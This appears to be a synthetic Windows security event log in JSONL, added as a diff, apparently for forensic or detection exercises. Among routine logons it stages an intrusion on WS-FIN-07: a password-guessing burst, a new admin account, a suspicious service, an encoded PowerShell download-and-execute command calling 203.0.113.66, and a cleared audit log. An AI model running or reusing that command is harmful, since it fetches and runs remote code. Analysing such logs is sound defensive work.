@@ -1,0 +1,88 @@
+{"EventID":4624,"TimeCreated":"2026-12-13T15:05:35Z","Computer":"WS-HR-02","TargetUserName":"m.lopez","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-13T16:03:47Z","Computer":"WS-HR-02","TargetUserName":"r.patel","IpAddress":"192.168.1.40","Message":"An account was successfully logged on."}
+{"EventID":4688,"TimeCreated":"2026-12-13T16:12:59Z","Computer":"WS-HR-02","TargetUserName":"j.smith","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4624,"TimeCreated":"2026-12-13T16:46:12Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"192.168.1.77","Message":"An account was successfully logged on."}
+{"EventID":4688,"TimeCreated":"2026-12-13T16:48:37Z","Computer":"WS-FIN-07","TargetUserName":"m.lopez","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4624,"TimeCreated":"2026-12-13T17:06:48Z","Computer":"DC01","TargetUserName":"a.khan","IpAddress":"10.0.0.12","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-13T17:21:15Z","Computer":"DC01","TargetUserName":"a.khan","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-13T17:40:23Z","Computer":"WS-FIN-07","TargetUserName":"k.nguyen","IpAddress":"10.0.0.12","Message":"An account was successfully logged on."}
+{"EventID":4688,"TimeCreated":"2026-12-13T17:57:14Z","Computer":"WS-FIN-07","TargetUserName":"k.nguyen","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4624,"TimeCreated":"2026-12-13T17:58:14Z","Computer":"WS-HR-02","TargetUserName":"k.nguyen","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-13T18:23:25Z","Computer":"DC01","TargetUserName":"a.khan","IpAddress":"192.168.1.77","Message":"An account was successfully logged on."}
+{"EventID":4625,"TimeCreated":"2026-12-13T20:30:00Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"203.0.113.66","Message":"An account failed to log on."}
+{"EventID":4625,"TimeCreated":"2026-12-13T20:30:20Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"203.0.113.66","Message":"An account failed to log on."}
+{"EventID":4625,"TimeCreated":"2026-12-13T20:30:40Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"203.0.113.66","Message":"An account failed to log on."}
+{"EventID":4625,"TimeCreated":"2026-12-13T20:31:00Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"203.0.113.66","Message":"An account failed to log on."}
+{"EventID":4625,"TimeCreated":"2026-12-13T20:31:20Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"203.0.113.66","Message":"An account failed to log on."}
+{"EventID":4625,"TimeCreated":"2026-12-13T20:31:40Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"203.0.113.66","Message":"An account failed to log on."}
+{"EventID":4625,"TimeCreated":"2026-12-13T20:32:00Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"203.0.113.66","Message":"An account failed to log on."}
+{"EventID":4625,"TimeCreated":"2026-12-13T20:32:20Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"203.0.113.66","Message":"An account failed to log on."}
+{"EventID":4625,"TimeCreated":"2026-12-13T20:32:40Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"203.0.113.66","Message":"An account failed to log on."}
+{"EventID":4625,"TimeCreated":"2026-12-13T20:33:00Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"203.0.113.66","Message":"An account failed to log on."}
+{"EventID":4625,"TimeCreated":"2026-12-13T20:33:20Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"203.0.113.66","Message":"An account failed to log on."}
+{"EventID":4625,"TimeCreated":"2026-12-13T20:33:40Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"203.0.113.66","Message":"An account failed to log on."}
+{"EventID":4624,"TimeCreated":"2026-12-13T20:35:00Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"203.0.113.66","Message":"An account was successfully logged on."}
+{"EventID":4720,"TimeCreated":"2026-12-13T20:36:00Z","Computer":"WS-FIN-07","TargetUserName":"svc_helpdesk","SubjectUserName":"j.smith","Message":"A user account was created."}
+{"EventID":4688,"TimeCreated":"2026-12-13T20:36:33Z","Computer":"DC01","TargetUserName":"r.patel","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4732,"TimeCreated":"2026-12-13T20:37:00Z","Computer":"WS-FIN-07","TargetUserName":"Administrators","MemberName":"svc_helpdesk","GroupName":"Administrators","SubjectUserName":"j.smith","Message":"A member was added to a security-enabled local group."}
+{"EventID":4624,"TimeCreated":"2026-12-13T20:37:04Z","Computer":"WS-HR-02","TargetUserName":"r.patel","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":7045,"TimeCreated":"2026-12-13T20:39:00Z","Computer":"WS-FIN-07","ServiceName":"UpdaterSvc","ImagePath":"C:\\Users\\Public\\updater.exe -s","SubjectUserName":"svc_helpdesk","Message":"A service was installed in the system."}
+{"EventID":4688,"TimeCreated":"2026-12-13T20:40:00Z","Computer":"WS-FIN-07","TargetUserName":"svc_helpdesk","ProcessName":"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe","CommandLine":"powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA2ADYALwBhAC4AcABzADEAJwApAA=="}
+{"EventID":1102,"TimeCreated":"2026-12-13T20:44:00Z","Computer":"WS-FIN-07","TargetUserName":"svc_helpdesk","Message":"The audit log was cleared."}
+{"EventID":4624,"TimeCreated":"2026-12-13T20:45:35Z","Computer":"DC01","TargetUserName":"k.nguyen","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-13T21:29:06Z","Computer":"WS-HR-02","TargetUserName":"svc_backup","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4688,"TimeCreated":"2026-12-13T21:33:27Z","Computer":"WS-HR-02","TargetUserName":"j.smith","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4688,"TimeCreated":"2026-12-13T22:00:22Z","Computer":"DC01","TargetUserName":"r.patel","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4624,"TimeCreated":"2026-12-13T22:07:42Z","Computer":"WS-FIN-07","TargetUserName":"m.lopez","IpAddress":"10.0.0.12","Message":"An account was successfully logged on."}
+{"EventID":4688,"TimeCreated":"2026-12-13T22:16:34Z","Computer":"DC01","TargetUserName":"m.lopez","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4688,"TimeCreated":"2026-12-13T22:44:53Z","Computer":"DC01","TargetUserName":"m.lopez","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4624,"TimeCreated":"2026-12-13T23:36:34Z","Computer":"WS-HR-02","TargetUserName":"a.khan","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-13T23:38:14Z","Computer":"DC01","TargetUserName":"a.khan","IpAddress":"10.0.0.12","Message":"An account was successfully logged on."}
+{"EventID":4688,"TimeCreated":"2026-12-14T00:37:16Z","Computer":"WS-FIN-07","TargetUserName":"m.lopez","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4624,"TimeCreated":"2026-12-14T00:39:30Z","Computer":"DC01","TargetUserName":"m.lopez","IpAddress":"10.0.0.12","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T00:54:29Z","Computer":"WS-HR-02","TargetUserName":"j.smith","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4688,"TimeCreated":"2026-12-14T01:12:48Z","Computer":"DC01","TargetUserName":"svc_backup","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4624,"TimeCreated":"2026-12-14T01:13:56Z","Computer":"WS-HR-02","TargetUserName":"j.smith","IpAddress":"192.168.1.77","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T01:27:16Z","Computer":"DC01","TargetUserName":"r.patel","IpAddress":"192.168.1.77","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T01:47:34Z","Computer":"WS-HR-02","TargetUserName":"k.nguyen","IpAddress":"192.168.1.40","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T02:04:51Z","Computer":"WS-HR-02","TargetUserName":"r.patel","IpAddress":"192.168.1.40","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T02:13:47Z","Computer":"WS-FIN-07","TargetUserName":"svc_backup","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4688,"TimeCreated":"2026-12-14T02:34:57Z","Computer":"WS-HR-02","TargetUserName":"j.smith","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4688,"TimeCreated":"2026-12-14T02:42:45Z","Computer":"WS-HR-02","TargetUserName":"r.patel","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4688,"TimeCreated":"2026-12-14T02:42:57Z","Computer":"DC01","TargetUserName":"j.smith","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4624,"TimeCreated":"2026-12-14T02:46:07Z","Computer":"DC01","TargetUserName":"k.nguyen","IpAddress":"192.168.1.77","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T02:49:32Z","Computer":"DC01","TargetUserName":"r.patel","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T03:19:01Z","Computer":"WS-HR-02","TargetUserName":"a.khan","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T03:50:19Z","Computer":"WS-HR-02","TargetUserName":"m.lopez","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T04:52:01Z","Computer":"WS-HR-02","TargetUserName":"j.smith","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4688,"TimeCreated":"2026-12-14T05:08:01Z","Computer":"DC01","TargetUserName":"svc_backup","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4624,"TimeCreated":"2026-12-14T05:08:10Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T05:09:01Z","Computer":"WS-HR-02","TargetUserName":"r.patel","IpAddress":"192.168.1.40","Message":"An account was successfully logged on."}
+{"EventID":4688,"TimeCreated":"2026-12-14T05:13:32Z","Computer":"DC01","TargetUserName":"svc_backup","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4624,"TimeCreated":"2026-12-14T05:22:41Z","Computer":"DC01","TargetUserName":"svc_backup","IpAddress":"192.168.1.77","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T05:35:36Z","Computer":"WS-FIN-07","TargetUserName":"r.patel","IpAddress":"192.168.1.77","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T05:57:33Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T06:57:01Z","Computer":"WS-HR-02","TargetUserName":"k.nguyen","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T07:02:02Z","Computer":"DC01","TargetUserName":"svc_backup","IpAddress":"10.0.0.12","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T07:22:32Z","Computer":"WS-FIN-07","TargetUserName":"k.nguyen","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T07:41:31Z","Computer":"WS-HR-02","TargetUserName":"r.patel","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T08:06:56Z","Computer":"WS-FIN-07","TargetUserName":"j.smith","IpAddress":"10.0.0.12","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T08:12:12Z","Computer":"WS-FIN-07","TargetUserName":"a.khan","IpAddress":"10.0.0.12","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T08:33:00Z","Computer":"WS-FIN-07","TargetUserName":"m.lopez","IpAddress":"10.0.0.12","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T08:35:26Z","Computer":"WS-FIN-07","TargetUserName":"a.khan","IpAddress":"192.168.1.40","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T08:50:23Z","Computer":"DC01","TargetUserName":"r.patel","IpAddress":"192.168.1.40","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T09:52:47Z","Computer":"WS-HR-02","TargetUserName":"j.smith","IpAddress":"192.168.1.40","Message":"An account was successfully logged on."}
+{"EventID":4688,"TimeCreated":"2026-12-14T10:29:40Z","Computer":"WS-HR-02","TargetUserName":"r.patel","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4624,"TimeCreated":"2026-12-14T10:32:52Z","Computer":"DC01","TargetUserName":"r.patel","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4688,"TimeCreated":"2026-12-14T11:38:28Z","Computer":"DC01","TargetUserName":"m.lopez","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4688,"TimeCreated":"2026-12-14T11:41:59Z","Computer":"WS-FIN-07","TargetUserName":"r.patel","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4624,"TimeCreated":"2026-12-14T12:02:23Z","Computer":"WS-HR-02","TargetUserName":"j.smith","IpAddress":"192.168.1.77","Message":"An account was successfully logged on."}
+{"EventID":4688,"TimeCreated":"2026-12-14T12:14:39Z","Computer":"DC01","TargetUserName":"j.smith","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4688,"TimeCreated":"2026-12-14T12:15:36Z","Computer":"WS-FIN-07","TargetUserName":"k.nguyen","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4688,"TimeCreated":"2026-12-14T12:23:11Z","Computer":"DC01","TargetUserName":"j.smith","ProcessName":"C:\\Windows\\System32\\svchost.exe","CommandLine":"svchost.exe -k netsvcs -p"}
+{"EventID":4624,"TimeCreated":"2026-12-14T12:41:45Z","Computer":"DC01","TargetUserName":"k.nguyen","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T12:47:37Z","Computer":"WS-FIN-07","TargetUserName":"m.lopez","IpAddress":"10.0.0.25","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T13:19:07Z","Computer":"WS-FIN-07","TargetUserName":"k.nguyen","IpAddress":"192.168.1.77","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T13:37:37Z","Computer":"DC01","TargetUserName":"j.smith","IpAddress":"192.168.1.77","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T13:51:26Z","Computer":"WS-HR-02","TargetUserName":"k.nguyen","IpAddress":"192.168.1.77","Message":"An account was successfully logged on."}
+{"EventID":4624,"TimeCreated":"2026-12-14T14:01:00Z","Computer":"DC01","TargetUserName":"m.lopez","IpAddress":"192.168.1.77","Message":"An account was successfully logged on."}
